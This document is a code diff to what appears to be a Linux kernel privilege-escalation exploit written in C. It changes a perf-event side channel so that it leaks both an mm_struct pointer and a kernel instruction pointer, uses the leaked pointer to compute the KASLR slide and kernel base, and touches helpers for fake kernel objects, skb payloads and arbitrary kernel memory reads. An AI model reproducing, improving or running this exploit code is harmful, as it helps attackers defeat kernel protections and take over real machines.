@@ -15,6 +15,7 @@ static pid_t child_leak;
 
 uintptr_t page_base;
 uintptr_t last_mm_struct;
+static uintptr_t last_perf_ip;
 uintptr_t fake_lock;
 uintptr_t fake_w0;
 uintptr_t fake_task;
@@ -291,7 +292,7 @@ void init_p0_profile(void) {
 uintptr_t p0_data_alias(uintptr_t image_addr) {
   uintptr_t off = image_addr - KIMAGE_TEXT_BASE;
   uintptr_t phys = p0_kernel_phys_load + off;
-  return ((phys - P0_PHYS_OFFSET) | P0_PAGE_OFFSET);
+  return (phys - P0_PHYS_OFFSET) + P0_PAGE_OFFSET;
 }
 
 uintptr_t p0_alias_image_offset(uintptr_t data_alias) {
@@ -418,6 +419,7 @@ pid_t clone_child(void) {
 
 struct perf_mm_cand {
   uintptr_t mm;
+  uintptr_t ip;
   int votes;
 };
 
@@ -432,7 +434,7 @@ struct perf_mm_stats {
 };
 
 static int perf_ip_in_munmap_x22(uintptr_t ip) {
-  if (ip < KIMAGE_TEXT_BASE || ip >= DIRECT_MAP_END) return 0;
+  if (ip < KIMAGE_TEXT_BASE || ip >= DIRECT_MAP_BASE) return 0;
   uintptr_t off = (ip - KIMAGE_TEXT_BASE) & KERNEL_TEXT_ALIGN_MASK;
   return off >= (K419_MUNMAP_X22_START & KERNEL_TEXT_ALIGN_MASK) &&
          off < (K419_MUNMAP_X22_END & KERNEL_TEXT_ALIGN_MASK);
@@ -485,6 +487,7 @@ static void perf_scan_mm_samples(const unsigned char *ring, size_t ring_sz,
           }
           if (i == *nc && *nc < PERF_MM_CAND_MAX) {
             cands[*nc].mm = mm;
+            cands[*nc].ip = ip;
             cands[*nc].votes = 1;
             (*nc)++;
           }
@@ -496,7 +499,8 @@ static void perf_scan_mm_samples(const unsigned char *ring, size_t ring_sz,
   *tailp = tail;
 }
 
-static uintptr_t leak_mm_via_perf(void) {
+static uintptr_t leak_mm_via_perf(uintptr_t *ip_out) {
+  if (ip_out) *ip_out = 0;
   struct perf_event_attr pe;
   memset(&pe, 0, sizeof(pe));
   pe.type = PERF_TYPE_SOFTWARE;
@@ -550,6 +554,7 @@ static uintptr_t leak_mm_via_perf(void) {
     for (int c = 0; c < nc; c++) {
       if (cands[c].votes >= 2) {
         result = cands[c].mm;
+        if (ip_out) *ip_out = cands[c].ip;
         break;
       }
     }
@@ -566,7 +571,10 @@ static uintptr_t leak_mm_via_perf(void) {
     for (int c = 0; c < nc; c++) {
       if (best < 0 || cands[c].votes > cands[best].votes) best = c;
     }
-    if (best >= 0 && cands[best].votes >= 2) result = cands[best].mm;
+    if (best >= 0 && cands[best].votes >= 2) {
+      result = cands[best].mm;
+      if (ip_out) *ip_out = cands[best].ip;
+    }
     if (!result) {
       pr_warning("perf mm leak miss samples=%u window=%u ptr=%u best=%d "
                  "first_ip=%016zx\n",
@@ -587,6 +595,10 @@ static uintptr_t leak_mm_via_perf(void) {
 
 pid_t clone_leak_child(void) {
   int p[2];
+  struct {
+    uintptr_t mm;
+    uintptr_t ip;
+  } leak = {0, 0};
   SYSCHK(pipe(p));
   pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
   if (child == 0) {
@@ -595,8 +607,8 @@ pid_t clone_leak_child(void) {
     if (getppid() == 1) {
       _exit(0);
     }
-    uintptr_t leaked = leak_mm_via_perf();
-    ssize_t n = write(p[1], &leaked, sizeof(leaked));
+    leak.mm = leak_mm_via_perf(&leak.ip);
+    ssize_t n = write(p[1], &leak, sizeof(leak));
     (void)n;
     close(p[1]);
     for (;;) {
@@ -604,14 +616,17 @@ pid_t clone_leak_child(void) {
     }
   }
   close(p[1]);
-  uintptr_t leaked = 0;
   ssize_t got;
   do {
-    got = read(p[0], &leaked, sizeof(leaked));
+    got = read(p[0], &leak, sizeof(leak));
   } while (got < 0 && errno == EINTR);
-  if (got != (ssize_t)sizeof(leaked)) leaked = 0;
+  if (got != (ssize_t)sizeof(leak)) {
+    leak.mm = 0;
+    leak.ip = 0;
+  }
   close(p[0]);
-  last_mm_struct = leaked;
+  last_mm_struct = leak.mm;
+  last_perf_ip = leak.ip;
   return child;
 }
 
@@ -916,6 +931,17 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   }
 
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
+  if (last_perf_ip) {
+    uintptr_t aligned_ip = last_perf_ip & ~KERNEL_TEXT_ALIGN_MASK;
+    if (aligned_ip >= KIMAGE_TEXT_BASE + 0x200000ULL &&
+        aligned_ip < DIRECT_MAP_BASE) {
+      kaslr_slide = aligned_ip - (KIMAGE_TEXT_BASE + 0x200000ULL);
+      kaslr_base = KIMAGE_TEXT_BASE + kaslr_slide;
+      kaslr_done = 1;
+      pr_info("perf mm leak ip=%016zx slide=%016zx base=%016zx\n",
+              last_perf_ip, kaslr_slide, kaslr_base);
+    }
+  }
   if (!prepare_skb_payload(base, payload_mode)) {
     for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
       kill_child(prepare_ctx.childs[i]);
@@ -1060,7 +1086,7 @@ int is_kernel_ptr(uintptr_t value) {
 }
 
 int is_direct_ptr(uintptr_t value) {
-  return value >= DIRECT_MAP_BASE && value < DIRECT_MAP_END;
+  return value >= DIRECT_MAP_BASE && value <= DIRECT_MAP_END;
 }
 
 uint64_t kernel_read64(int fd, uintptr_t target) {
